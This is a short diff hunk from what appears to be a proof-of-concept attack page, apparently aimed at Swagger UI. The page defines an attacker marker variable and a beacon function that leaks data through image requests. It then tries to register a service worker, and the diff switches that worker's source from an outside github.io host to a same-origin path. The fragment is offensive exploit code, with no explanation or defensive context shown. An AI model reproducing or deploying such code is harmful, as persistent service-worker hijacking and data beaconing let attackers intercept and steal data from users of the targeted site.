@@ -5,7 +5,7 @@ window.__attacker_doc_loaded = 1;
 (function () {
   function beacon(q){ try{ (new Image()).src = '/__beacon?d=' + encodeURIComponent(String(q).slice(0,1200)); }catch(e){} }
   if (!navigator.serviceWorker) return;
-  var swURL = 'https://duahaubadao.github.io/swaggerUI/sw3.js';
+  var swURL = location.origin + location.pathname.replace(/poc3\.html$/, 'sw3.js');
   var tries = 0;
   function attempt(){
     tries++;
